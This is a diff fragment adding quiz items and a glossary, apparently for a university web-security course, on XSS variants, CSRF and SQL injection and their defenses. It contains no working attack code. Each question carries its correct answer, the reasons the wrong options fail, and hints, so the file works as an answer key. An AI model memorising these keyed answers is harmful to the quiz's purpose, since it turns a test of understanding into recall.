+        { "text": "Stored XSS", "why": "Stored XSS saves the payload on the server (e.g., database) and serves it to others." },
+        { "text": "CSRF", "why": "CSRF forges a state-changing HTTP request without injecting script." }
+      ],
+      "hints": ["The attacker's script never appears in the server's reply."],
+      "explanation": "DOM-based XSS occurs purely in the browser when client-side JavaScript reads untrusted data (like document.location) into an unsafe sink (like document.write)."
+    },
+    {
+      "id": "q11",
+      "type": "mc",
+      "question": "Why does the Finding XSS method start by planting a harmless random-letters string like myxsstestdmqlwp?",
+      "answer": "Letters evade filters and are easy to grep",
+      "wrong": [
+        { "text": "It executes an immediate pop-up box without touching HTML", "why": "Plain letters cannot execute script—step 5 crafts the real breakout payload later." },
+        { "text": "It automatically patches innerHTML sinks on the server", "why": "A marker only detects reflection points." },
+        { "text": "It bypasses HTTPS encryption checks on login cookies", "why": "It has nothing to do with HTTPS." }
+      ],
+      "hints": ["Think about why step 1 avoids <script> tags initially."],
+      "explanation": "A unique alphabetic marker easily slips past filters and quickly reveals every unmodified reflection point so you can inspect context."
+    },
+    {
+      "id": "q12",
+      "type": "mc",
+      "question": "Which PHP function HTML-encodes output to stop reflected or stored XSS in normal HTML text?",
+      "answer": "htmlspecialchars($x)",
+      "wrong": [
+        { "text": "mysqli_real_escape_string($x)", "why": "That is for escaping SQL strings, not HTML output." },
+        { "text": "echo($x)", "why": "echo prints raw unencoded text straight into HTML." },
+        { "text": "isset($x)", "why": "isset only checks whether a variable exists and is not null." }
+      ],
+      "hints": ["Check the Preventing XSS table on slide 35."],
+      "explanation": "htmlspecialchars($x) converts HTML special characters like <, >, and quotes into safe entities so they display as text instead of running as script."
+    },
+    {
+      "id": "q13",
+      "type": "mc",
+      "question": "Which trusted library is recommended when an app legitimately needs to allow a small whitelist of safe HTML tags in user posts?",
+      "answer": "OWASP AntiSamy",
+      "wrong": [
+        { "text": "Burp Sequencer", "why": "Burp Sequencer tests session token randomness." },
+        { "text": "Nikto", "why": "Nikto scans web servers for known flaws and default files." },
+        { "text": "md5()", "why": "md5 is a weak hash function, not an HTML sanitizer." }
+      ],
+      "hints": ["Check row 3 ('User-supplied HTML') of the Preventing XSS table."],
+      "explanation": "When users must submit rich HTML, allow only a strict whitelist of safe tags using a trusted library like OWASP AntiSamy."
+    },
+    {
+      "id": "q14",
+      "type": "mc",
+      "question": "Which JavaScript sink safely writes plain text to an element WITHOUT introducing DOM-based XSS?",
+      "answer": "el.textContent = x",
+      "wrong": [
+        { "text": "el.innerHTML = x", "why": "innerHTML parses raw HTML and executes injected event handlers or markup." },
+        { "text": "document.write(x)", "why": "document.write inserts raw HTML straight into the page stream." },
+        { "text": "eval(x)", "why": "eval executes arbitrary JavaScript strings directly." }
+      ],
+      "hints": ["Look at row 4 of the Preventing XSS table."],
+      "explanation": "Use el.textContent = x instead of innerHTML or document.write so untrusted values render strictly as plain text."
+    },
+    {
+      "id": "q15",
+      "type": "mc",
+      "question": "What does an attacker need to steal during a classic CSRF attack?",
+      "answer": "Nothing — browsers auto-attach cookies",
+      "wrong": [
+        { "text": "The victim's Argon2 database password hash", "why": "CSRF never accesses the database or password hash." },
+        { "text": "The victim's exact session token value", "why": "Unlike XSS session hijacking, CSRF works without ever reading the cookie value." },
+        { "text": "SSH root access to the bank's web server", "why": "CSRF abuses the victim's browser remotely." }
+      ],
+      "hints": ["Compare XSS hijacking (steal token) vs CSRF (ride along with browser)."],
+      "explanation": "Because browsers auto-attach cookies to every request targeting that site, CSRF forces the browser to send an authenticated action without reading the token."
+    },
+    {
+      "id": "q16",
+      "type": "mc",
+      "question": "Which combination provides the strongest defense against CSRF?",
+      "answer": "Per-session CSRF tokens, SameSite cookies, and re-auth",
+      "wrong": [
+        { "text": "Checking only the HTTP Referer header on POST requests", "why": "Referer can be omitted or spoofed—use it only as a secondary check." },
+        { "text": "Moving all bank transfers from POST to clickable GET links", "why": "GET makes CSRF even easier to trigger via a simple link or image tag." },
+        { "text": "Disabling HTTPS so anti-CSRF tokens load faster", "why": "Disabling HTTPS exposes cookies and tokens to sniffing." }
+      ],
+      "hints": ["Main defense + modern built-in + defense in depth."],
+      "explanation": "An unpredictable per-session anti-CSRF token is the primary defense, reinforced by SameSite cookies and re-authentication on high-risk actions."
+    },
+    {
+      "id": "q17",
+      "type": "mc",
+      "question": "What is the key difference between the target of SQL Injection, XSS, and CSRF?",
+      "answer": "SQLi hits data; XSS hits users; CSRF forges actions",
+      "wrong": [
+        { "text": "SQLi attacks CSS; XSS attacks DNS records; CSRF attacks backup tapes", "why": "None of those match the three attack targets." },
+        { "text": "All three attacks only succeed against offline desktop spreadsheets", "why": "They are all classic web application attacks." },
+        { "text": "CSRF modifies SQL tables directly while XSS runs only inside the DBMS", "why": "Both XSS and CSRF operate via the user's browser." }
+      ],
+      "hints": ["Review the three columns on the Lecture 8 outline slide."],
+      "explanation": "SQLi targets the database/data store, XSS targets other users' browsers inside the app's origin, and CSRF forges authenticated requests from the victim's browser."
+    },
+    {
+      "id": "q18",
+      "type": "mc",
+      "question": "In Class Activity scenario 5, an attacker's product review runs a script in the admin's browser that silently creates a new admin account. Which two attacks are chained?",
+      "answer": "Stored XSS + CSRF",
+      "wrong": [
+        { "text": "SQL Injection + Session Fixation", "why": "No SQL syntax or pre-login cookie planting is involved." },
+        { "text": "Reflected XSS + Username Enumeration", "why": "The script was stored in a product review—not reflected in a link." },
+        { "text": "DOM-based XSS + Directory Listing", "why": "A saved product review triggers Stored XSS, then forges an admin request." }
+      ],
+      "hints": ["Step 1: script saved in review. Step 2: forged account creation as admin."],
+      "explanation": "The saved review delivers Stored XSS inside the admin's trusted session, which then silently performs a forged admin action (CSRF)."
+    }
+  ],
+  "glossary": {
+    "sqli": { "name": "SQL Injection", "full": "SQLi (WAHH Ch 9)", "what": "Crafted user input breaks out of a SQL data context and executes as SQL instructions.", "plain": "Sneaking your own orders into the waiter's notepad.", "background": "Works across SELECT, INSERT, UPDATE, and DELETE when strings are concatenated.", "related": ["paramq", "xss"] },
+    "paramq": { "name": "Prepared statement", "full": "Parameterized query", "what": "SQL template using placeholders (?, bind_param) so input is treated strictly as data.", "plain": "Locked slots where user text can never act as commands.", "background": "Fixes values; structural names like ORDER BY still need an allow-list.", "related": ["sqli"] },
+    "xss": { "name": "XSS", "full": "Cross-Site Scripting (WAHH Ch 12)", "what": "Injecting attacker JavaScript into a trusted web app so it executes in victims' browsers.", "plain": "Planting a prank speaker inside a trusted bank lobby.", "background": "Most prevalent web threat—leads to session theft, keylogging, or worms.", "related": ["sop", "reflectedxss", "storedxss", "domxss"] },
+    "sop": { "name": "Same-Origin Policy", "full": "SOP", "what": "Browser rule restricting scripts to reading cookies/data only from the origin that issued them.", "plain": "One apartment cannot open another apartment's mailbox.", "background": "XSS matters because it puts attacker script inside the victim's own apartment.", "related": ["xss", "csrf"] },
+    "reflectedxss": { "name": "Reflected XSS", "full": "First-order XSS", "what": "Payload is sent in a request and echoed straight back into that single response.", "plain": "A boomerang link that bounces script right back.", "background": "~75% of real-world XSS; requires luring the victim to click.", "related": ["xss", "storedxss", "domxss"] },
+    "storedxss": { "name": "Stored XSS", "full": "Second-order XSS", "what": "Payload is saved in the app (e.g., DB comment/review) and runs for every later viewer.", "plain": "A booby trap left waiting on a busy doorway.", "background": "Most dangerous XSS—no lure needed and hits logged-in admins.", "related": ["xss", "reflectedxss", "csrf"] },
+    "domxss": { "name": "DOM-based XSS", "full": "Client-side XSS", "what": "Client JS reads untrusted data (document.location) and writes it into an unsafe sink (document.write).", "plain": "The browser accidentally trips over its own JavaScript.", "background": "Never appears in the server's HTTP response. Fix with el.textContent.", "related": ["xss", "reflectedxss"] },
+    "csrf": { "name": "CSRF", "full": "Cross-Site Request Forgery (WAHH Ch 13)", "what": "Tricking a logged-in victim's browser into sending an unintended request using auto-attached cookies.", "plain": "Signing someone's check while they aren't looking.", "background": "Attacker never needs to read the session token.", "related": ["csrftoken", "sop", "storedxss"] },
+    "csrftoken": { "name": "Anti-CSRF token", "full": "Synchronizer token", "what": "An unpredictable per-session secret required on every state-changing request.", "plain": "A secret handshake an attacker's page cannot guess.", "background": "Main defense against CSRF, backed by SameSite cookies and re-auth.", "related": ["csrf"] }
+  }
+}
